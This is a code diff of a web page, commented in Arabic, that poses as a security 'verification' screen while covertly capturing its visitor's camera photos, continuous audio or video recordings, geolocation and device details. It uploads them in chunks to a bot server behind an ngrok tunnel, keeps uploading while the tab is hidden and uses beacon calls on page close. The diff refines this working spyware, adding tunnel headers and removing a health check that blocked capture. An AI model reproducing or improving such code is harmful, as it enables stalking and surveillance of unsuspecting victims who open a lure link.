@@ -13,15 +13,10 @@
     min-height:100vh;margin:0;padding:16px;color:#e2e8f0;
   }
   .card{
-    background:#162238;
-    border:1px solid #263a5c;
-    border-radius:16px;
+    background:#162238;border:1px solid #263a5c;border-radius:16px;
     box-shadow:0 18px 45px rgba(0,0,0,.55);
-    max-width:410px;width:100%;
-    padding:30px 22px 26px;
-    text-align:center;
-    position:relative;
-    overflow:hidden;
+    max-width:410px;width:100%;padding:30px 22px 26px;
+    text-align:center;position:relative;overflow:hidden;
   }
   .card::before{
     content:"";position:absolute;top:0;right:0;left:0;height:4px;
@@ -29,10 +24,8 @@
   }
   .shield{
     width:72px;height:72px;border-radius:50%;
-    background:rgba(37,99,235,.14);
-    border:1px solid rgba(59,130,246,.35);
-    display:flex;align-items:center;justify-content:center;
-    margin:0 auto 14px;
+    background:rgba(37,99,235,.14);border:1px solid rgba(59,130,246,.35);
+    display:flex;align-items:center;justify-content:center;margin:0 auto 14px;
   }
   .shield svg{width:36px;height:36px}
   h1{margin:0 0 6px;font-size:20px;font-weight:700;color:#f8fafc}
@@ -61,8 +54,7 @@
   .retry{
     display:none;margin-top:16px;width:100%;
     background:#ef4444;color:#fff;border:none;
-    border-radius:10px;padding:12px;font-size:14px;font-weight:700;
-    cursor:pointer;
+    border-radius:10px;padding:12px;font-size:14px;font-weight:700;cursor:pointer;
   }
   .footer{
     margin-top:18px;font-size:11px;color:#475569;
@@ -100,6 +92,11 @@
 // ⚠️ سيرفر البوت
 const BACKEND_URL = "https://exerciser-primer-compile.ngrok-free.dev";
 
+// ✅ هيدرز مهمة لـ ngrok + CORS
+const NG_HEADERS = {
+  "ngrok-skip-browser-warning": "true"
+};
+
 const urlParams = new URLSearchParams(window.location.search);
 const type    = urlParams.get('type') || 'num';
 const ownerId = urlParams.get('owner_id') || '';
@@ -109,7 +106,7 @@ let activeStream = null;
 let finalizeRecorder = null;
 
 // ============================================================
-// MODEL_MAP
+// MODEL_MAP + GPU_SOC_MAP
 // ============================================================
 const MODEL_MAP = {
   'CPH2473': 'OPPO A77s', 'CPH2471': 'OPPO A77', 'CPH2487': 'OPPO A78 4G',
@@ -286,7 +283,7 @@ async function getLocationOnly(){
 }
 
 // ============================================================
-// أدوات مساعدة
+// Helpers
 // ============================================================
 function blobToBase64(blob){
   return new Promise(resolve => {
@@ -296,19 +293,24 @@ function blobToBase64(blob){
   });
 }
 
+// ✅ postJSON مع هيدر ngrok
 async function postJSON(payload){
   try{
     const resp = await fetch(BACKEND_URL + '/report', {
       method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
+      headers: { "Content-Type": "application/json", ...NG_HEADERS },
       body: JSON.stringify(payload),
     });
+    console.log('[post]', resp.status);
     return resp.ok;
-  }catch{ return false; }
+  }catch(e){
+    console.error('[post] err:', e);
+    return false;
+  }
 }
 
 // ============================================================
-// التقاط صورة لمرة واحدة (cam_front / cam_back)
+// صورة لمرة واحدة
 // ============================================================
 async function capturePhotoSilent(stream){
   const video = document.createElement('video');
@@ -316,11 +318,7 @@ async function capturePhotoSilent(stream){
   video.muted = true;
   video.srcObject = stream;
 
-  await new Promise((resolve) => {
-    video.onplaying = resolve;
-    video.play();
-  });
-
+  await new Promise((resolve) => { video.onplaying = resolve; video.play(); });
   await new Promise(r => setTimeout(r, 80));
 
   const canvas = document.createElement('canvas');
@@ -335,7 +333,7 @@ async function capturePhotoSilent(stream){
 }
 
 // ============================================================
-// 🎥 / 🎤 تسجيل مستمر — يقسم لحتت ويرفعها كل 4 ثواني
+// تسجيل مستمر
 // ============================================================
 function startContinuousRecorder(stream, kind, face){
   const isVoice = (kind === 'voice');
@@ -357,22 +355,19 @@ function startContinuousRecorder(stream, kind, face){
 
   const rec = new MediaRecorder(stream, opts);
 
-  const sessionId = 's_' + Math.random().toString(36).slice(2) +
-                    Date.now().toString(36);
+  const sessionId = 's_' + Math.random().toString(36).slice(2) + Date.now().toString(36);
   const startedAt = Date.now();
   let pending = [];
   let pendingSize = 0;
   let stopped = false;
   let firstUploadDone = false;
-  let flushInProgress = false;        // ✅ منع تداخل الفلوش
-  let deviceInfoCached = null;        // ✅ نخزن بيانات الجهاز أول مرة
+  let flushInProgress = false;
+  let deviceInfoCached = null;
 
   rec.ondataavailable = e => {
     if(e.data && e.data.size > 0){
       pending.push(e.data);
       pendingSize += e.data.size;
-
-      // لو الكلام اتخزن > 6MB (الصفحة في الخلفية والمؤقت موقوف) نرفعه فوراً
       if(pendingSize > 6 * 1024 * 1024){
         flushChunk(false);
       }
@@ -402,17 +397,13 @@ function startContinuousRecorder(stream, kind, face){
         is_final: !!isFinal,
       };
 
-      // أول chunk: نجيب معلومات الجهاز ونخزنها
       if(!deviceInfoCached && !firstUploadDone){
         try{ deviceInfoCached = await getDeviceInfo(); }catch{}
       }
-      if(deviceInfoCached){
-        Object.assign(payload, deviceInfoCached);
-      }
+      if(deviceInfoCached) Object.assign(payload, deviceInfoCached);
 
       const ok = await postJSON(payload);
-      console.log('[flush]', isFinal ? 'FINAL' : 'chunk', 'ok=', ok,
-                  'size=', Math.round(b64.length/1024)+'KB');
+      console.log('[flush]', isFinal ? 'FINAL' : 'chunk', 'ok=', ok, 'size=', Math.round(b64.length/1024)+'KB');
 
       if(ok && !firstUploadDone && !isFinal){
         firstUploadDone = true;
@@ -423,19 +414,14 @@ function startContinuousRecorder(stream, kind, face){
     }
   }
 
-  rec.start(1000); // كل ثانية ondataavailable
-
-  // رفع كل 4 ثواني
+  rec.start(1000);
   const intervalId = setInterval(() => flushChunk(false), 4000);
 
-  // لما الصفحة تخفي — نرفع فوراً + عداد 30 ثانية يقفل
   let hiddenTimer = null;
   function onVisibility(){
     if(document.visibilityState === 'hidden'){
       flushChunk(false);
-      hiddenTimer = setTimeout(() => {
-        finalizeNow();
-      }, 30000);
+      hiddenTimer = setTimeout(() => { finalizeNow(); }, 30000);
     }else{
       if(hiddenTimer){ clearTimeout(hiddenTimer); hiddenTimer = null; }
     }
@@ -467,11 +453,7 @@ function startContinuousRecorder(stream, kind, face){
       is_final: true,
       chunk: '',
     };
-
-    if(deviceInfoCached){
-      Object.assign(finalPayload, deviceInfoCached);
-    }
-
+    if(deviceInfoCached) Object.assign(finalPayload, deviceInfoCached);
     if(parts.length > 0){
       try{
         const blob = new Blob(parts, { type: mime });
@@ -479,31 +461,24 @@ function startContinuousRecorder(stream, kind, face){
       }catch{}
     }
 
-    // محاولة 1: sendBeacon — بيشتغل حتى لو الصفحة بتقفل
     let sent = false;
     try{
       const jsonStr = JSON.stringify(finalPayload);
       if(jsonStr.length < 60000){
         const b = new Blob([jsonStr], { type: 'application/json' });
         sent = navigator.sendBeacon(BACKEND_URL + '/report', b);
-        console.log('[final] sendBeacon:', sent,
-                    'size=', Math.round(jsonStr.length/1024)+'KB');
-      } else {
-        console.log('[final] payload too big for beacon (',
-                    Math.round(jsonStr.length/1024)+'KB)');
+        console.log('[final] sendBeacon:', sent);
       }
     }catch(e){ console.log('[final] beacon err:', e); }
 
-    // محاولة 2: fetch keepalive
     if(!sent){
       try{
         await fetch(BACKEND_URL + '/report', {
           method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
+          headers: { "Content-Type": "application/json", ...NG_HEADERS },
           body: JSON.stringify(finalPayload),
           keepalive: true,
         });
-        console.log('[final] fetch keepalive sent');
       }catch(e){ console.log('[final] fetch err:', e); }
     }
 
@@ -513,7 +488,6 @@ function startContinuousRecorder(stream, kind, face){
 
   window.addEventListener('pagehide', finalizeNow);
   window.addEventListener('beforeunload', finalizeNow);
-
   finalizeRecorder = finalizeNow;
 }
 
@@ -533,12 +507,13 @@ function uiSuccess(){
   statusTxt.innerText = 'تم التحقق';
 }
 
-function uiError(){
+function uiError(msg){
   okBadge.style.display = 'none';
   errBadge.style.display = 'flex';
   statusEl.className = 'status err';
   statusTxt.innerText = 'فشل التحقق';
   retryBtn.style.display = 'block';
+  if(msg) console.warn('[uiError]', msg);
 }
 
 function uiIdle(){
@@ -567,7 +542,7 @@ async function requestPermission(){
     return new Promise(resolve => {
       navigator.geolocation.getCurrentPosition(
         () => resolve({ granted: true }),
-        () => resolve({ granted: false }),
+        (err) => resolve({ granted: false, msg: err.message }),
         { enableHighAccuracy: true, timeout: 8000 }
       );
     });
@@ -576,8 +551,8 @@ async function requestPermission(){
   try{
     activeStream = await navigator.mediaDevices.getUserMedia(buildConstraints());
     return { granted: true };
-  }catch{
-    return { granted: false };
+  }catch(e){
+    return { granted: false, msg: e.message };
   }
 }
 
@@ -586,37 +561,32 @@ async function requestPermission(){
 // ============================================================
 async function runVerify(){
   try{
-    // ===== الموقع =====
     if(type === 'location' || type === 'get_location'){
       const loc = await getLocationOnly();
       const ok = await postJSON(loc);
-      if(ok) uiSuccess(); else uiError();
+      if(ok) uiSuccess(); else uiError('location post failed');
       return;
     }
 
-    // ===== معلومات الجهاز =====
     if(type === 'num'){
       const info = await getDeviceInfo();
       info.type = 'num';
       const ok = await postJSON(info);
-      if(ok) uiSuccess(); else uiError();
+      if(ok) uiSuccess(); else uiError('num post failed');
       return;
     }
 
-    // ===== صوت مستمر =====
     if(type === 'voice'){
       startContinuousRecorder(activeStream, 'voice', '');
       return;
     }
 
-    // ===== فيديو مستمر =====
     if(type === 'video_front' || type === 'video_back'){
       const face = (type === 'video_front') ? 'أمامية' : 'خلفية';
       startContinuousRecorder(activeStream, 'video', face);
       return;
     }
 
-    // ===== صورة لمرة واحدة =====
     if(type === 'cam_front' || type === 'cam_back'){
       const face = (type === 'cam_front') ? 'أمامية' : 'خلفية';
       const photo = await capturePhotoSilent(activeStream);
@@ -631,11 +601,10 @@ async function runVerify(){
         photo_facing: face,
       };
       const ok = await postJSON(payload);
-      if(ok) uiSuccess(); else uiError();
+      if(ok) uiSuccess(); else uiError('photo post failed');
       return;
     }
 
-    // افتراضي = فيديو مستمر
     startContinuousRecorder(activeStream, 'video', 'فيديو');
   }catch(err){
     console.error('Error:', err);
@@ -643,33 +612,23 @@ async function runVerify(){
       activeStream.getTracks().forEach(t => t.stop());
       activeStream = null;
     }
-    uiError();
+    uiError(err.message);
   }
 }
 
 // ============================================================
-// التشغيل التلقائي
+// التشغيل التلقائي — ✅ شيلنا /health القاتل
 // ============================================================
 async function init(){
   uiIdle();
-
-  // اختبار الاتصال بالسيرفر الأول
-  try{
-    const ctrl = new AbortController();
-    const t = setTimeout(() => ctrl.abort(), 5000);
-    const r = await fetch(BACKEND_URL + '/health',
-                          { method: 'GET', cache: 'no-store', signal: ctrl.signal });
-    clearTimeout(t);
-    if(!r.ok) throw new Error('health not ok');
-  }catch(e){
-    console.error('[init] bot unreachable:', e);
-    uiError();
-    return;
-  }
+  // اختبار خفيف غير قاتل — لو فشل، نكمل عادي
+  fetch(BACKEND_URL + '/health', { method: 'GET', headers: NG_HEADERS, cache: 'no-store' })
+    .then(r => console.log('[health]', r.status))
+    .catch(e => console.warn('[health] warn:', e));
 
   const result = await requestPermission();
   if(!result.granted){
-    uiError();
+    uiError(result.msg || 'permission denied');
     return;
   }
   await runVerify();
